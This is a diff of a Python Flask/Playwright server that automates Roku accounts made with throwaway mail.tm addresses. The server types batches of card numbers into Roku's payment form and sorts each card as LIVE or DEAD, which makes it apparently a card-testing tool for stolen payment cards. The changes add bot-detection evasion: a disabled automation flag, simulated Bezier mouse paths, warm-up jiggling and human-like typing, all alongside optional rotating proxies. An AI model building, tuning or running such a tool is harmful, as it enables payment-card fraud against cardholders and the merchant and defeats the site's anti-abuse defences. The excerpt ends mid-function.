@@ -1,20 +1,14 @@
-# server.py — v7.8
-#  · v7.8: FIX CRÍTICO url_at_submit se leía después del click → falso negativo
-#  · v7.8: FIX CRÍTICO _force_fill dispara input+change+blur para React/MUI
-#  · v7.8: FIX submit robusto — verifica disabled/aria-disabled + fallback form.submit() JS
-#  · v7.8: FIX selectores OTP expandidos (data-cy verification, aria-label, placeholder)
-#  · v7.8: detección de bloqueos dentro del loop de _wait_login_outcome
-#  · Worker dedicado Playwright (fix thread-safety → modal persiste entre requests)
-#  · DEAD → NO cierra modal; siguiente tarjeta solo replace 16 dígitos + fecha + Guardar
-#  · LIVE → cierra modal (se reabre para la siguiente)
-#  · Screenshot SIEMPRE, capturado ANTES de cerrar Playwright
-#  · Proxy Smartproxy con rotación de IP por sesión
-#  · v7.6: reload timeout → abortar (no colgar el worker)
-#  · v7.6: _w_close_session con timeouts + pkill fallback
-#  · v7.6: worker timeout 180s, Retry-After 60, /api/cancel-current
-#  · v7.7: submit con 3 estrategias + screenshot post-submit + detección de bloqueos
-#  · v7.7: _wait_login_outcome con logs progreso + fail-fast 45s
-#  · v7.7: _detect_otp_prompt optimizado (inputs primero)
+# server.py — v8.0
+#  · Rewrite basado en checker.py v5.5 (login que SÍ funciona)
+#  · FIX CRÍTICO: slow_mo=150 (no 0) → React procesa cada evento
+#  · FIX CRÍTICO: _human_type char-by-char (no fill()) → React actualiza estado
+#  · FIX CRÍTICO: _warmup antes de login, _human_settle después
+#  · FIX CRÍTICO: post-OTP NO navega, espera redirect natural de Roku
+#  · FIX CRÍTICO: submit simple (role button + Enter), no 5 estrategias
+#  · Worker dedicado Playwright (modal persiste entre requests)
+#  · Proxy OPCIONAL (default OFF — puede ser bloqueado por Roku)
+#  · Screenshot SIEMPRE + endpoints /api/debug/screenshots para verlos
+#  · Versión estable para recuperar funcionalidad base
 import os
 import re
 import time
@@ -27,7 +21,7 @@ import uuid
 import secrets
 import subprocess
 from datetime import datetime
-from flask import Flask, request, jsonify
+from flask import Flask, request, jsonify, send_file
 from flask_cors import CORS
 from playwright.sync_api import sync_playwright, TimeoutError as PlaywrightTimeout
 
@@ -36,16 +30,19 @@ from mailtm_email import MailTMEmail
 
 # ========== CONFIGURACIÓN ==========
 HEADLESS = os.environ.get('HEADLESS', 'false').lower() == 'true'
+SLOW_MO = int(os.environ.get('SLOW_MO', '150'))  # 🔑 clave para React/MUI
 ROKU_HOME_URL = 'https://my.roku.com/'
 ROKU_ACCOUNT_URL = 'https://my.roku.com/account'
 ROKU_PAYMENT_URL = 'https://my.roku.com/payment/account'
 
 SYNC_TOKEN = os.environ.get('SYNC_TOKEN', '')
+DEBUG_BROWSE_TOKEN = os.environ.get('DEBUG_BROWSE_TOKEN', '') or SYNC_TOKEN
 
 OTP_WAIT = int(os.environ.get('OTP_WAIT', '120'))
 MAX_RETRIES_PER_CARD = int(os.environ.get('MAX_RETRIES_PER_CARD', '2'))
 MAX_ACCOUNT_RETRIES = int(os.environ.get('MAX_ACCOUNT_RETRIES', '3'))
-POST_OTP_REDIRECT_WAIT = int(os.environ.get('POST_OTP_REDIRECT_WAIT', '45'))
+POST_OTP_REDIRECT_WAIT = int(os.environ.get('POST_OTP_REDIRECT_WAIT', '30'))
+POST_LOGIN_SETTLE = int(os.environ.get('POST_LOGIN_SETTLE', '3'))
 
 MAX_CONSECUTIVE_TEMP_ERRORS = int(os.environ.get('MAX_CONSECUTIVE_TEMP_ERRORS', '3'))
 
@@ -53,7 +50,7 @@ DEBUG_SCREENSHOTS_DIR = os.environ.get('DEBUG_SCREENSHOTS_DIR', './debug_screens
 ENABLE_DEBUG_SCREENSHOTS = os.environ.get('ENABLE_DEBUG_SCREENSHOTS', 'true').lower() == 'true'
 
 # ═══════════════════════════════════════════════════════════════════
-# 🔌 PROXY CONFIG (Smartproxy u otro HTTP rotativo con auth)
+# 🔌 PROXY (OPCIONAL — default OFF. Puede causar bloqueos de Roku)
 # ═══════════════════════════════════════════════════════════════════
 PROXY_ENABLED = os.environ.get('PROXY_ENABLED', 'false').lower() == 'true'
 PROXY_HOST = os.environ.get('PROXY_HOST', '')
@@ -121,29 +118,22 @@ def _url_is_auth(url):
 
 def _force_all_ready_on_boot():
     try:
-        stats_before = account_store.stats()
-        logger.warning(f"📊 Stats ANTES de force-ready: {stats_before}")
         all_accs = account_store.list_accounts()
-        logger.warning(f"📂 Cuentas encontradas en store: {len(all_accs)}")
         forced = 0
         for acc in all_accs:
             email = acc.get('email')
-            status = acc.get('status', 'unknown')
-            if email and status != 'ready':
+            if email and acc.get('status') != 'ready':
                 if account_store.force_ready(email):
                     forced += 1
-        stats_after = account_store.stats()
-        logger.warning(f"📊 Stats DESPUÉS: {stats_after} | forzadas: {forced}")
         return forced
     except Exception as e:
-        logger.error(f"❌ _force_all_ready_on_boot falló: {e}")
+        logger.error(f"❌ _force_all_ready_on_boot: {e}")
         return 0
 
 
 # ═══════════════════════════════════════════════════════════════════
 # WORKER DEDICADO
 # ═══════════════════════════════════════════════════════════════════
-
 _worker_queue = queue.Queue()
 _worker_results = {}
 _worker_results_lock = threading.Lock()
@@ -164,9 +154,7 @@ def _ensure_worker():
     with _worker_started_lock:
         if _worker_thread is not None and _worker_thread.is_alive():
             return
-        _worker_thread = threading.Thread(
-            target=_worker_loop, daemon=True, name="playwright-worker"
-        )
+        _worker_thread = threading.Thread(target=_worker_loop, daemon=True, name="playwright-worker")
         _worker_thread.start()
         logger.info("🧵 Worker Playwright iniciado")
 
@@ -225,7 +213,7 @@ def _kill_orphan_chromium(reason=""):
         return False
 
 
-# ── operaciones que corren DENTRO del worker ─────────────────
+# ── operaciones DENTRO del worker ────────────────────────────
 def _w_create_session():
     tried = []
     for attempt in range(1, MAX_ACCOUNT_RETRIES + 1):
@@ -257,9 +245,9 @@ def _w_create_session():
             )
             if proxy_config:
                 context_kwargs['proxy'] = proxy_config
-                logger.info(
-                    f"🔌 Proxy activo → {proxy_config['server']} | "
-                    f"user={proxy_config['username'][:80]}"
+                logger.warning(
+                    f"🔌 Proxy ACTIVO → {proxy_config['server']} "
+                    f"(puede causar bloqueos en Roku)"
                 )
             else:
                 logger.info("🔌 Proxy DESHABILITADO (conexión directa)")
@@ -279,6 +267,13 @@ def _w_create_session():
                 account_store.mark_ready(email, "login_failed_retry_available")
                 checker._cleanup(page, context, browser, playwright)
                 continue
+            # 🔑 Settle post-login (v5.5 pattern)
+            logger.info(f"⏳ Settle {POST_LOGIN_SETTLE}s después de login OK...")
+            time.sleep(POST_LOGIN_SETTLE)
+            try:
+                checker._human_settle(page, seconds=2)
+            except Exception:
+                pass
             _worker_state.update({
                 'checker': checker, 'playwright': playwright, 'browser': browser,
                 'context': context, 'page': page, 'account_email': email,
@@ -402,9 +397,7 @@ def _w_process_payment(cards):
     logger.info(f"🌐 [check-card] {len(cards)} tarjeta(s)")
 
     try:
-        card_results, close_reason = checker._process_payment(
-            page, cards, account_info=account_info
-        )
+        card_results, close_reason = checker._process_payment(page, cards, account_info=account_info)
     except Exception as e:
         logger.error(f"❌ Error en payment: {e}")
         try:
@@ -456,14 +449,8 @@ def _w_warm_session():
         }
     email, page = _w_create_session()
     if not page:
-        return {
-            'success': False, 'status': 'NO_ACCOUNTS',
-            'stats': account_store.stats(),
-        }
-    return {
-        'success': True, 'status': 'SESSION_READY',
-        'email': email, 'url': page.url,
-    }
+        return {'success': False, 'status': 'NO_ACCOUNTS', 'stats': account_store.stats()}
+    return {'success': True, 'status': 'SESSION_READY', 'email': email, 'url': page.url}
 
 
 def _w_end_session():
@@ -472,11 +459,11 @@ def _w_end_session():
 
 
 # =====================================================================
-# CHECKER — v7.8
+# CHECKER — v8.0 (basado en v5.5 que funciona)
 # =====================================================================
 class RokuPaymentChecker:
-    PAYMENT_PAUSE = 0.8
-    FAST_PAUSE = 0.3
+    PAYMENT_PAUSE = 2.5
+    FAST_PAUSE = 0.5
 
     def __init__(self, headless=True):
         self.headless = headless
@@ -521,10 +508,7 @@ class RokuPaymentChecker:
                 if ENABLE_DEBUG_SCREENSHOTS:
                     try:
                         ts = datetime.now().strftime('%Y%m%d_%H%M%S_%f')[:-3]
-                        path = os.path.join(
-                            DEBUG_SCREENSHOTS_DIR,
-                            f"{ts}_result_{reason}_{card_last4}.png"
-                        )
+                        path = os.path.join(DEBUG_SCREENSHOTS_DIR, f"{ts}_result_{reason}_{card_last4}.png")
                         with open(path, 'wb') as f:
                             f.write(ss)
                         logger.info(f"📸 resultado guardado: {path}")
@@ -544,7 +528,6 @@ class RokuPaymentChecker:
             return
         try:
             self._capture_result_state(page, "0000", reason)
-            logger.info(f"📸 screenshot final (fallback): {reason}")
         except Exception:
             pass
 
@@ -578,18 +561,16 @@ class RokuPaymentChecker:
         ])
 
     def _launch_browser(self, playwright):
-        logger.info(f"🌐 Lanzando Chromium (headless={self.headless})...")
+        logger.info(f"🌐 Lanzando Chromium (headless={self.headless}, slow_mo={SLOW_MO})...")
         browser = playwright.chromium.launch(
             headless=self.headless,
-            slow_mo=0,
+            slow_mo=SLOW_MO,  # 🔑 KEY FIX: React necesita delays entre eventos
             args=[
                 '--no-sandbox', '--disable-setuid-sandbox',
                 '--disable-blink-features=AutomationControlled',
                 '--disable-dev-shm-usage',
                 '--no-first-run', '--no-default-browser-check',
-                '--disable-gpu', '--disable-software-rasterizer',
-                '--disable-application-cache',
-                '--disk-cache-size=1', '--media-cache-size=1',
+                '--window-size=1366,768',
             ]
         )
         logger.info("🌐 Chromium lanzado ✅")
@@ -604,173 +585,165 @@ class RokuPaymentChecker:
             except Exception:
                 pass
 
-    def _human_delay(self, min_s=0.05, max_s=0.15):
+    # ── HUMAN BEHAVIOR ───────────────────────────────────────
+    def _human_delay(self, min_s=0.3, max_s=0.8):
         time.sleep(random.uniform(min_s, max_s))
 
-    # ── DETECCIÓN DE ESTADO ──────────────────────────────────
-    def _page_is_logged_in(self, page):
+    def _bezier_move(self, page, start, end, steps=25):
         try:
-            url = (page.url or "").lower()
-            if _url_is_auth(url):
-                return False
-            for sel in [
-                'button:has-text("Actualizar métodos de pago")',
-                '[data-cy="payment-title"]',
-                'p:has-text("Tarjeta de crédito o débito")',
-                'text=Reemplazar el método de pago',
-                'a[href*="/account"] >> text=Mi cuenta',
-                'nav >> text=Mi cuenta',
-                'button:has-text("Agregar método de pago")',
-                'input#roku-pay-card-form-number',
-            ]:
-                try:
-                    if page.locator(sel).first.is_visible(timeout=300):
-                        return True
-                except Exception:
-                    pass
-            try:
-                dialogs = page.locator('[role="dialog"]')
-                for i in range(min(dialogs.count(), 3)):
-                    d = dialogs.nth(i)
-                    if d.is_visible(timeout=100):
-                        txt = (d.inner_text(timeout=200) or "").lower()
-                        if any(kw in txt for kw in
-                               ('tarjeta', 'card', 'cvv', 'vence', 'vencimiento', 'expir')):
-                            return True
-            except Exception:
-                pass
-            return False
-        except Exception:
-            return False
-
-    def _page_is_auth(self, page):
-        try:
-            url = (page.url or "").lower()
-            if _url_is_auth(url):
-                return True
-            for sel in [
-                'input[type="password"]',
-                'input[type="email"]',
-                'input#email',
-                'input#password',
-                'button:has-text("Iniciar sesión")',
-                'button:has-text("Sign In")',
-            ]:
-                try:
-                    if page.locator(sel).first.is_visible(timeout=200):
-                        return True
-                except Exception:
-                    pass
-            return False
-        except Exception:
-            return False
-
-    def _wait_for_login_state(self, page, timeout_s=6):
-        start = time.time()
-        while time.time() - start < timeout_s:
-            try:
-                url = (page.url or "").lower()
-                if _url_is_auth(url):
-                    return 'auth'
-                if self._page_is_logged_in(page):
-                    return 'logged_in'
-                if 'payment/account' in url:
-                    time.sleep(0.3)
-                    continue
-            except Exception:
-                pass
-            time.sleep(0.2)
-        return 'unknown'
-
-    # ── FILL HELPERS ─────────────────────────────────────────
-    def _verify_fill(self, locator, value):
-        try:
-            current = locator.input_value() or ""
-            value_digits = re.sub(r'\D', '', value)
-            if value_digits and len(value_digits) >= 4:
-                return re.sub(r'\D', '', current) == value_digits
-            return current == value
-        except Exception:
-            return False
-
-    def _wait_for_input(self, page, selectors, timeout_s=10):
-        start = time.time()
-        while time.time() - start < timeout_s:
-            for sel in selectors:
-                try:
-                    loc = page.locator(sel).first
-                    if loc.count() > 0:
-                        try:
-                            loc.wait_for(state='visible', timeout=500)
-                            return loc
-                        except Exception:
-                            pass
-                except Exception:
-                    pass
-            time.sleep(0.2)
-        return None
-
-    def _force_fill(self, locator, value):
-        """
-        v7.8: dispara input+change+blur+Tab para que React/MUI registren el valor.
-        Sin esto, Roku mantiene el botón submit internamente bloqueado.
-        """
-        try:
-            locator.click(timeout=3000)
-        except Exception:
-            try:
-                locator.click(force=True, timeout=2000)
-            except Exception:
-                pass
-        try:
-            locator.fill("", timeout=2000)
+            sx, sy = start
+            ex, ey = end
+            cx = sx + (ex - sx) * 0.5 + random.randint(-100, 100)
+            cy = sy + (ey - sy) * 0.5 + random.randint(-100, 100)
+            for i in range(1, steps + 1):
+                t = i / steps
+                x = (1 - t) ** 2 * sx + 2 * (1 - t) * t * cx + t ** 2 * ex
+                y = (1 - t) ** 2 * sy + 2 * (1 - t) * t * cy + t ** 2 * ey
+                page.mouse.move(x, y)
+                time.sleep(random.uniform(0.005, 0.02))
         except Exception:
             pass
 
-        filled = False
+    def _human_move_to(self, page, x, y):
         try:
-            locator.fill(value, timeout=3000)
-            filled = True
+            vp = page.viewport_size or {'width': 1366, 'height': 768}
+            self._bezier_move(
+                page,
+                (random.randint(100, vp['width'] - 100), random.randint(100, vp['height'] - 100)),
+                (x, y),
+            )
         except Exception:
             try:
-                locator.fill(value, force=True, timeout=3000)
-                filled = True
+                page.mouse.move(x, y)
             except Exception:
-                try:
-                    locator.press_sequentially(value, timeout=10000)
-                    filled = True
-                except Exception:
-                    return False
+                pass
 
-        if filled:
-            # v7.8: notificar a React/MUI que el valor cambió
+    def _warmup(self, page, seconds=5):
+        logger.info(f"🔥 Warm-up: {seconds}s...")
+        start = time.time()
+        vp = page.viewport_size or {'width': 1366, 'height': 768}
+        while time.time() - start < seconds:
             try:
-                locator.dispatch_event("input")
+                self._human_move_to(
+                    page,
+                    random.randint(150, vp['width'] - 150),
+                    random.randint(150, vp['height'] - 150),
+                )
+                self._human_delay(0.4, 1.0)
+                if random.random() < 0.4:
+                    page.mouse.wheel(0, random.randint(80, 400))
+                    self._human_delay(0.3, 0.8)
+            except Exception:
+                break
+
+    def _human_settle(self, page, seconds=2):
+        try:
+            start = time.time()
+            vp = page.viewport_size or {'width': 1366, 'height': 768}
+            while time.time() - start < seconds:
+                self._human_move_to(
+                    page,
+                    random.randint(150, vp['width'] - 150),
+                    random.randint(150, vp['height'] - 150),
+                )
+                self._human_delay(0.3, 0.7)
+        except Exception:
+            pass
+
+    def _jiggle(self, page):
+        try:
+            vp = page.viewport_size or {'width': 1366, 'height': 768}
+            self._human_move_to(
+                page,
+                random.randint(100, vp['width'] - 100),
+                random.randint(100, vp['height'] - 100),
+            )
+            self._human_delay(0.3, 0.8)
+        except Exception:
+            pass
+
+    def _human_type(self, page, locator, value, field_name):
+        """
+        🔑 KEY FIX: type char-by-char con delays.
+        React/MUI requiere keydown events reales para actualizar su state.
+        fill() NO funciona con Roku.
+        """
+        try:
+            locator.scroll_into_view_if_needed(timeout=3000)
+            box = locator.bounding_box()
+            if box:
+                self._human_move_to(
+                    page,
+                    box['x'] + box['width'] * 0.5,
+                    box['y'] + box['height'] * 0.5,
+                )
+                self._human_delay(0.2, 0.5)
+            locator.click()
+            self._human_delay(0.3, 0.7)
+            try:
+                locator.fill("")
             except Exception:
                 pass
+            self._human_delay(0.2, 0.4)
+            for char in value:
+                locator.type(char, delay=0)
+                if random.random() < 0.15:
+                    time.sleep(random.uniform(0.15, 0.4))
+                else:
+                    time.sleep(random.uniform(0.05, 0.15))
+            self._human_delay(0.3, 0.6)
+            if locator.input_value() == value:
+                logger.info(f"   ✅ {field_name} = '{value}'")
+                return True
+            return False
+        except Exception as e:
+            logger.debug(f"human_type {field_name}: {e}")
+            return False
+
+    def _try_fill(self, page, candidates, value, field_name):
+        for sel in candidates:
             try:
-                locator.dispatch_event("change")
+                loc = page.locator(sel).first
+                if loc.count() == 0:
+                    continue
+                if not loc.is_visible() or not loc.is_editable():
+                    continue
+                if self._human_type(page, loc, value, field_name):
+                    return True
             except Exception:
                 pass
-            try:
-                locator.dispatch_event("blur")
-            except Exception:
-                pass
-            # v7.8: Tab para forzar validación onBlur
-            try:
-                locator.press("Tab")
-            except Exception:
-                pass
-        return filled
+        logger.error(f"   ❌ NO se pudo rellenar {field_name}")
+        return False
 
     def _fill_mui_input(self, page, selector_candidates, value, field_name):
+        value_digits = re.sub(r'\D', '', value)
+        is_numeric = len(value_digits) >= 6
         for sel in selector_candidates:
             try:
                 loc = page.locator(sel).first
                 if loc.count() == 0 or not loc.is_visible():
                     continue
-                if self._force_fill(loc, value) and self._verify_fill(loc, value):
-                    logger.info(f"      ✅ {field_name} = '{loc.input_value()}'")
+                box = loc.bounding_box()
+                if box:
+                    self._human_move_to(
+                        page,
+                        box['x'] + box['width'] * 0.5,
+                        box['y'] + box['height'] * 0.5,
+                    )
+                    self._human_delay(0.2, 0.5)
+                loc.click()
+                self._human_delay(0.2, 0.4)
+                loc.fill("", timeout=3000)
+                self._human_delay(0.1, 0.3)
+                for char in value:
+                    loc.type(char, delay=0)
+                    time.sleep(random.uniform(0.04, 0.12))
+                self._human_delay(0.4, 0.8)
+                current = loc.input_value()
+                current_digits = re.sub(r'\D', '', current)
+                match = (current_digits == value_digits) if is_numeric else (current == value)
+                if match:
+                    logger.info(f"      ✅ {field_name} = '{current}'")
                     return True
             except Exception:
                 pass
@@ -778,49 +751,42 @@ class RokuPaymentChecker:
 
     def _replace_card_number(self, page, card_number):
         expected_digits = re.sub(r'\D', '', card_number)
-        for sel in [
-            'input#roku-pay-card-form-number',
-            'input[data-cy="roku-pay-card-form-number-input"]',
-            'input[name="cc_number"]',
-            'input[autocomplete="cc-number"]',
-            'input[autocomplete*="cc-number" i]',
-        ]:
+        for sel in ['input#roku-pay-card-form-number',
+                    'input[data-cy="roku-pay-card-form-number-input"]',
+                    'input[name="cc_number"]']:
             try:
                 loc = page.locator(sel).first
-                if loc.count() == 0:
+                if loc.count() == 0 or not loc.is_visible():
                     continue
-                try:
-                    loc.wait_for(state='visible', timeout=2000)
-                except Exception:
-                    pass
-                if not loc.is_visible():
-                    continue
-                if not self._force_fill(loc, card_number):
-                    continue
-                current = loc.input_value()
-                if re.sub(r'\D', '', current) == expected_digits:
-                    logger.info(f"      ✅ Número reemplazado = '{current}'")
+                box = loc.bounding_box()
+                if box:
+                    self._human_move_to(page, box['x'] + box['width'] / 2, box['y'] + box['height'] / 2)
+                    self._human_delay(0.2, 0.4)
+                loc.dblclick()
+                self._human_delay(0.3, 0.6)
+                page.keyboard.press("Backspace")
+                self._human_delay(0.2, 0.4)
+                if loc.input_value():
+                    loc.fill("")
+                    self._human_delay(0.1, 0.3)
+                for char in card_number:
+                    loc.type(char, delay=0)
+                    time.sleep(random.uniform(0.05, 0.15))
+                self._human_delay(0.4, 0.8)
+                if re.sub(r'\D', '', loc.input_value()) == expected_digits:
+                    logger.info(f"      ✅ Número reemplazado = '{loc.input_value()}'")
                     return True
             except Exception:
                 pass
         return False
 
     def _fill_card_number_smart(self, page, card_number):
-        for sel in [
-            'input#roku-pay-card-form-number',
-            'input[data-cy="roku-pay-card-form-number-input"]',
-            'input[name="cc_number"]',
-            'input[autocomplete="cc-number"]',
-        ]:
+        for sel in ['input#roku-pay-card-form-number',
+                    'input[data-cy="roku-pay-card-form-number-input"]',
+                    'input[name="cc_number"]']:
             try:
                 loc = page.locator(sel).first
-                if loc.count() == 0:
-                    continue
-                try:
-                    loc.wait_for(state='visible', timeout=1500)
-                except Exception:
-                    pass
-                if not loc.is_visible():
+                if loc.count() == 0 or not loc.is_visible():
                     continue
                 current = loc.input_value() or ""
                 if len(re.sub(r'\D', '', current)) >= 13:
@@ -849,19 +815,21 @@ class RokuPaymentChecker:
                     pass
             if not filled:
                 self._fill_mui_input(page, selectors, value, name)
+                self._human_delay(0.3, 0.7)
 
     def _close_modal_x(self, page):
         try:
             btn = page.locator('button:has(svg path[d*="M4.565 4.146"])').first
             if btn.count() > 0 and btn.is_visible():
+                self._human_move_to(page, 0, 0)
                 btn.click()
-                self._human_delay(0.3, 0.6)
+                self._human_delay(1.5, 2.5)
                 return True
         except Exception:
             pass
         try:
             page.keyboard.press("Escape")
-            self._human_delay(0.2, 0.4)
+            self._human_delay(1.0, 2.0)
             return True
         except Exception:
             pass
@@ -873,10 +841,6 @@ class RokuPaymentChecker:
             'input[data-cy="roku-pay-card-form-number-input"]',
             'input[name="cc_number"]',
             'input[autocomplete="cc-number"]',
-            'input[autocomplete*="cc-number" i]',
-            'input[id*="card" i][type="text"]',
-            'input[name*="card" i][type="text"]',
-            '[data-cy*="card-form" i]',
         ]:
             try:
                 loc = page.locator(sel).first
@@ -884,254 +848,116 @@ class RokuPaymentChecker:
                     return True
             except Exception:
                 pass
-        try:
-            dialogs = page.locator('[role="dialog"]')
-            for i in range(min(dialogs.count(), 3)):
-                d = dialogs.nth(i)
-                if d.is_visible(timeout=100):
-                    txt = (d.inner_text(timeout=200) or "").lower()
-                    if any(kw in txt for kw in
-                           ('tarjeta', 'card', 'cvv', 'vence', 'vencimiento', 'expir')):
-                        return True
-        except Exception:
-            pass
         return False
 
     def _open_card_panel_normal(self, page):
         try:
             option = page.locator('p:has-text("Tarjeta de crédito o débito")').first
             if option.count() > 0 and option.is_visible():
+                box = option.bounding_box()
+                if box:
+                    self._human_move_to(page, box['x'] + box['width'] / 2, box['y'] + box['height'] / 2)
+                    self._human_delay(0.3, 0.7)
                 option.click()
                 logger.info("   ✅ Panel abierto")
-                self._human_delay(0.3, 0.6)
+                self._human_delay(1.5, 2.5)
                 return True
         except Exception:
             pass
         try:
-            page.locator('text=Tarjeta de crédito').first.click(timeout=2000)
+            self._human_delay(0.5, 1.0)
+            page.locator('text=Tarjeta de crédito').first.click(timeout=3000)
             logger.info("   ✅ Panel abierto (fallback)")
-            self._human_delay(0.3, 0.6)
+            self._human_delay(1.5, 2.5)
             return True
         except Exception:
             pass
         return False
 
     def _click_replace_payment_method(self, page):
-        self._human_delay(0.2, 0.4)
-        clicked = False
+        self._human_delay(1.0, 2.0)
+        replace_clicked = False
         try:
             link = page.locator('[data-cy="roku-pay-mop-card-replace-link"]').first
             if link.count() > 0 and link.is_visible():
+                box = link.bounding_box()
+                if box:
+                    self._human_move_to(page, box['x'] + box['width'] / 2, box['y'] + box['height'] / 2)
+                    self._human_delay(0.3, 0.6)
                 link.click()
-                clicked = True
+                replace_clicked = True
         except Exception:
             pass
-        if not clicked:
+        if not replace_clicked:
             try:
                 link = page.get_by_text('Reemplazar el método de pago').first
                 if link.count() > 0 and link.is_visible():
                     link.click()
-                    clicked = True
+                    replace_clicked = True
             except Exception:
                 pass
-        if not clicked:
+        if not replace_clicked:
             return self._open_card_panel_normal(page)
-        self._human_delay(0.4, 0.8)
-        if self._modal_is_open(page):
-            logger.info("   ✅ Panel abierto (tras Reemplazar)")
-            return True
+        self._human_delay(1.5, 2.5)
         return self._open_card_panel_normal(page)
 
-    def _open_panel_any(self, page):
-        if self._page_is_auth(page):
-            self._debug_shot(page, "panel_start_in_auth")
-            return False
-        if self._open_card_panel_normal(page):
-            return True
-        self._debug_shot(page, "panel_normal_failed")
-        logger.info("   ℹ️ Panel normal falló → probando 'Reemplazar'")
-        if self._click_replace_payment_method(page):
-            return True
-        self._debug_shot(page, "panel_replace_failed")
-        return False
-
-    def _ensure_login_after_reload(self, page, account_info):
-        if not self._page_is_auth(page):
-            return True
-        logger.warning(f"   ⚠️ Re-login mismo contexto")
+    def _page_is_auth(self, page):
         try:
-            ok = self.login_existing_account(
-                page, account_info['email'], account_info['password'],
-                account_info.get('email_id'), account_info.get('mailtm_password'),
-            )
-            if ok:
-                logger.info("   ✅ Re-login OK")
-                if 'payment/account' not in page.url.lower():
-                    try:
-                        page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=20000)
-                        self._human_delay(0.5, 1.0)
-                    except Exception:
-                        pass
+            url = (page.url or "").lower()
+            if _url_is_auth(url):
                 return True
-            return False
-        except Exception as e:
-            logger.error(f"   ❌ Excepción re-login: {e}")
-            return False
-
-    def _navigate_to_payment_page(self, page, account_info=None):
-        if self._page_is_auth(page):
-            self._debug_shot(page, "nav_in_auth")
-            logger.warning(f"   ⚠️ En signin → relogin in-place")
-            if account_info and account_info.get('password'):
+            for sel in [
+                'input[type="password"]', 'input#password',
+                'button:has-text("Iniciar sesión")', 'button:has-text("Sign In")',
+            ]:
                 try:
-                    ok = self.login_existing_account(
-                        page, account_info['email'], account_info['password'],
-                        account_info.get('email_id'), account_info.get('mailtm_password'),
-                    )
-                    if ok:
-                        if 'payment/account' not in page.url.lower():
-                            try:
-                                page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=20000)
-                                self._human_delay(0.5, 1.0)
-                            except Exception:
-                                pass
-                        st = self._wait_for_login_state(page, timeout_s=4)
-                        return st == 'logged_in'
-                except Exception as e:
-                    logger.error(f"   ❌ Re-login excepción: {e}")
-            return False
-
-        if 'payment/account' in page.url.lower():
-            st = self._wait_for_login_state(page, timeout_s=3)
-            if st == 'logged_in':
-                return True
-            if st == 'auth':
-                return False
-            logger.info("   ℹ️ payment URL sin señales → re-goto")
-            try:
-                page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=20000)
-                self._human_delay(0.8, 1.5)
-                st = self._wait_for_login_state(page, timeout_s=5)
-                if st == 'auth':
-                    return False
-                return True
-            except Exception:
-                return False
-
-        if 'my.roku.com/account' not in page.url.lower():
-            if 'my.roku.com' not in page.url.lower():
-                try:
-                    page.goto(ROKU_HOME_URL, wait_until='domcontentloaded', timeout=20000)
-                    self._human_delay(0.3, 0.6)
-                except PlaywrightTimeout:
-                    pass
-            clicked = False
-            try:
-                account_link = page.get_by_role("menuitem", name="Mi cuenta").first
-                if account_link.count() == 0:
-                    account_link = page.locator('a.nav-link[href*="/account"]').first
-                if account_link.count() > 0 and account_link.is_visible():
-                    account_link.click()
-                    self._human_delay(0.4, 0.8)
-                    clicked = True
-            except Exception:
-                pass
-            if not clicked or 'my.roku.com/account' not in page.url.lower():
-                try:
-                    page.goto(ROKU_ACCOUNT_URL, wait_until='domcontentloaded', timeout=20000)
-                    self._human_delay(0.4, 0.8)
-                except PlaywrightTimeout:
-                    pass
-
-        if self._page_is_auth(page):
-            return False
-
-        clicked_payment = False
-        try:
-            payment_btn = page.locator(
-                'p[data-cy="payment-title"], '
-                'a[href*="/payment"], '
-                'button:has-text("Actualizar métodos de pago")'
-            ).first
-            if payment_btn.count() == 0:
-                payment_btn = page.get_by_text(re.compile(
-                    r"actualizar m[ée]todos de pago|update payment", re.IGNORECASE
-                )).first
-            if payment_btn.count() > 0 and payment_btn.is_visible():
-                payment_btn.click()
-                self._human_delay(0.5, 1.0)
-                clicked_payment = True
-        except Exception:
-            pass
-
-        if 'payment/account' in page.url.lower():
-            st = self._wait_for_login_state(page, timeout_s=3)
-            return st in ('logged_in', 'unknown')
-
-        if not clicked_payment:
-            try:
-                page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=20000)
-                self._human_delay(0.3, 0.6)
-            except PlaywrightTimeout:
-                pass
-
-        st = self._wait_for_login_state(page, timeout_s=3)
-        return st in ('logged_in', 'unknown')
-
-    def _ensure_modal_ready(self, page, account_info=None):
-        if self._modal_is_open(page):
-            logger.info("   ✅ Modal YA abierto → reutilizando")
-            return True
-
-        if not self._navigate_to_payment_page(page, account_info=account_info):
-            logger.error("   ❌ No llegamos a payment")
-            self._debug_shot(page, "nav_failed_final")
-            return False
-
-        if self._modal_is_open(page):
-            logger.info("   ✅ Modal abierto tras navegar")
-            return True
-
-        self._debug_shot(page, "panel_before_open")
-        if self._open_panel_any(page):
-            self._debug_shot(page, "panel_opened_first_try")
-            return True
-
-        logger.warning("   ⚠️ Panel no abre → reload + retry")
-        reload_ok = False
-        try:
-            page.reload(wait_until='domcontentloaded', timeout=15000)
-            reload_ok = True
-            self._human_delay(0.8, 1.5)
-        except Exception as e:
-            logger.warning(f"   ⚠️ Reload falló: {e}")
-
-        if not reload_ok:
-            logger.error("   ❌ Reload timeout → página muerta, abortando")
-            return False
-
-        if self._page_is_auth(page):
-            if account_info and not self._ensure_login_after_reload(page, account_info):
-                self._debug_shot(page, "panel_relogin_failed")
-                return False
-            if 'payment/account' not in page.url.lower():
-                try:
-                    page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=20000)
-                    self._human_delay(0.5, 1.0)
+                    if page.locator(sel).first.is_visible(timeout=200):
+                        return True
                 except Exception:
                     pass
-            if self._modal_is_open(page):
-                logger.info("   ✅ Modal abierto tras relogin")
-                return True
+            return False
+        except Exception:
+            return False
 
-        if self._open_panel_any(page):
-            self._debug_shot(page, "panel_opened_after_reload")
-            return True
+    def _page_is_logged_in(self, page):
+        try:
+            url = (page.url or "").lower()
+            if _url_is_auth(url):
+                return False
+            for sel in [
+                'button:has-text("Actualizar métodos de pago")',
+                '[data-cy="payment-title"]',
+                'p:has-text("Tarjeta de crédito o débito")',
+                'text=Reemplazar el método de pago',
+                'input#roku-pay-card-form-number',
+            ]:
+                try:
+                    if page.locator(sel).first.is_visible(timeout=300):
+                        return True
+                except Exception:
+                    pass
+            return False
+        except Exception:
+            return False
 
-        logger.error("   ❌ Panel no abre tras reload+retry")
-        self._debug_shot(page, "panel_failed_final")
-        return False
+    def _wait_for_login_state(self, page, timeout_s=6):
+        start = time.time()
